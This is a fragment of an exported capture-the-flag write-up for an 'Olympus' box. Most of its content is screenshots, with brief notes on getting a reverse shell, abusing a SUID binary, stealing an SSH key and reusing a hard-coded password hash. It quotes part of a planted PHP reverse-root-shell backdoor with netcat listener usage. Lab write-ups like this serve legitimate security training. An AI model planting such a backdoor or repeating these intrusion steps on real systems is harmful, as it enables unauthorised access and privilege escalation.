href="Olympus/image%206.png"><img style="width:709.9710693359375px" src="Olympus/image%206.png"/></a></figure><figure id="1cee7660-b64c-80ae-a318-da4d254ca189" class="image"><a href="Olympus/image%207.png"><img style="width:709.9710693359375px" src="Olympus/image%207.png"/></a></figure><p id="1cee7660-b64c-80d5-9aa3-d060ea2acc2f" class="">the file name has changed now let’s reverse shell</p><figure id="1cee7660-b64c-8000-b5f4-c0cce8eb67df" class="image"><a href="Olympus/image%208.png"><img style="width:709.9591674804688px" src="Olympus/image%208.png"/></a></figure><p id="1cee7660-b64c-80b4-af6e-eacb05b0cda1" class="">
+</p><p id="1cee7660-b64c-80f6-9319-c8e5a47f4ee3" class="">boom we got our shell</p><figure id="1cee7660-b64c-80d0-80e9-e538b2e5b065" class="image"><a href="Olympus/image%209.png"><img style="width:709.91162109375px" src="Olympus/image%209.png"/></a></figure><p id="1cee7660-b64c-80d8-8ca3-e30ecf6d7817" class="">
+</p><figure id="1cee7660-b64c-80b7-b53e-f3fabd455090" class="image"><a href="Olympus/image%2010.png"><img style="width:613.965087890625px" src="Olympus/image%2010.png"/></a></figure><p id="1cee7660-b64c-80fc-8613-ecb88a0ae6f8" class="">
+</p><p id="1cee7660-b64c-8026-afe1-e03913da3a0d" class="">cpu utils is the cloud platform utilities which help to manage data of server</p><figure id="1cee7660-b64c-8092-962f-daa2a1ebbeb9" class="image"><a href="Olympus/image%2011.png"><img style="width:709.947265625px" src="Olympus/image%2011.png"/></a></figure><p id="1cee7660-b64c-80bb-bab8-e34c8a2457bf" class="">It’s as I expected sudi bit of zeus </p><p id="1cee7660-b64c-809f-afbb-e133f954c183" class="">
+</p><figure id="1cee7660-b64c-80c9-b0a9-c374d1fc567c" class="image"><a href="Olympus/image%2012.png"><img style="width:709.9829711914062px" src="Olympus/image%2012.png"/></a></figure><p id="1cee7660-b64c-80bb-a9d0-e0ef5db9c738" class="">boom we got the id_rsa</p><figure id="1cee7660-b64c-8062-be0b-cd6a20affb5e" class="image"><a href="Olympus/image%2013.png"><img style="width:709.9829711914062px" src="Olympus/image%2013.png"/></a></figure><p id="1cee7660-b64c-807b-866d-f33a89be7924" class="">
+</p><figure id="1cee7660-b64c-802a-81b0-f6b2a64cec21" class="image"><a href="Olympus/image%2014.png"><img style="width:709.9710693359375px" src="Olympus/image%2014.png"/></a></figure><p id="1cee7660-b64c-80af-8149-d8e19d99c8f1" class="">very very offence</p><figure id="1cee7660-b64c-8030-9144-f989a050d4c5" class="image"><a href="Olympus/image%2015.png"><img style="width:709.9710693359375px" src="Olympus/image%2015.png"/></a></figure><p id="1cee7660-b64c-807b-8651-caa9744266cf" class="">
+</p><figure id="1cee7660-b64c-80a5-90f4-ccb65a84448c" class="image"><a href="Olympus/image%2016.png"><img style="width:709.947265625px" src="Olympus/image%2016.png"/></a></figure><p id="1cee7660-b64c-80d0-a959-c37cd3b7f772" class="">
+</p><p id="1cee7660-b64c-80f0-823d-f51820257ea8" class="">let’s login into ssh</p><figure id="1cee7660-b64c-8046-8f66-d1e899bc4845" class="image"><a href="Olympus/image%2017.png"><img style="width:709.9591674804688px" src="Olympus/image%2017.png"/></a></figure><p id="1cee7660-b64c-8090-aa1b-ef202429d2b6" class="">
+</p><p id="1cee7660-b64c-8013-81e1-cd85c0782f0d" class="">other than olympus and chat.olympus this folder exists outside the html </p><figure id="1cee7660-b64c-8088-8770-f004481e16db" class="image"><a href="Olympus/image%2018.png"><img style="width:709.9829711914062px" src="Olympus/image%2018.png"/></a></figure><p id="1cee7660-b64c-8068-8a07-e6fc393cca96" class="">
+</p><p id="1cee7660-b64c-80c8-8640-ec8d4f98fc64" class="">lol password is hardcoded</p><p id="1cee7660-b64c-80a9-9103-cff8ee9e1237" class="">a7c5ffcf139742f52a5267c4a0674129</p><p id="1cee7660-b64c-8081-b1ae-c88e87163e2f" class="">
+</p><p id="1cee7660-b64c-80c9-ad45-e77a43b1a2d6" class="">and also </p><p id="1cee7660-b64c-808d-b3e5-ed136c26b94a" class=""><br/></p><p id="1cee7660-b64c-8011-8271-dd8719e80ee9" class="">$host = htmlspecialchars(&quot;$_SERVER[HTTP_HOST]$_SERVER[REQUEST_URI]&quot;, ENT_QUOTES, &quot;UTF-8&quot;);</p><p id="1cee7660-b64c-80a8-8d92-eabf926b8ef4" class="">if(!isset($_GET[&quot;ip&quot;]) || !isset($_GET[&quot;port&quot;])) die(&quot;&lt;h2&gt;&lt;i&gt;snodew reverse root shell backdoor&lt;/i&gt;&lt;/h2&gt;&lt;h3&gt;Usage:&lt;/h3&gt;Locally: nc -vlp [port]&lt;/b</p><p id="1cee7660-b64c-800c-8878-ccb2d662e53c" class="">r&gt;Remote: $host?ip=[destination of listener]&amp;port=[listening port]&quot;);</p><p id="1cee7660-b64c-801f-a362-f8d6100badb9" class="">$ip = $_GET[&quot;ip&quot;]; $port = $_GET[&quot;port&quot;];</p><p id="1cee7660-b64c-8078-872e-c3a87b893cee" class="">also the above line is interesting and it looks like payload to reverse shell cause someone has create backendoor here</p><figure id="1cee7660-b64c-80ec-8851-da9bf9f9d92a" class="image"><a href="Olympus/image%2019.png"><img style="width:524.924560546875px" src="Olympus/image%2019.png"/></a></figure><p id="1cee7660-b64c-805d-948b-e8463757f8ac" class="">let’s analyze this i guess this is going to give us root shell </p><figure id="1cee7660-b64c-80aa-b9ba-f8e463f8c74f" class="image"><a href="Olympus/image%2020.png"><img style="width:709.947265625px" src="Olympus/image%2020.png"/></a></figure><p id="1cee7660-b64c-8003-afba-c0c2770f450d" class="">as i expected</p><figure id="1cee7660-b64c-80b2-8258-f5ef54118f9b" class="image"><a href="Olympus/image%2021.png"><img style="width:709.9710693359375px" src="Olympus/image%2021.png"/></a></figure><p id="1cee7660-b64c-805f-8cc3-ebffbe7f9934" class="">he said regex can be useful let’s boom it</p><figure id="1cee7660-b64c-8076-a9c8-fcc4683caae6" class="image"><a href="Olympus/image%2022.png"><img style="width:709.9710693359375px" src="Olympus/image%2022.png"/></a></figure><p id="1cee7660-b64c-80f9-92b2-c6719cc19fd2" class="">
+</p></div></article><span class="sans" style="font-size:14px;padding-top:2em"></span></body></html>
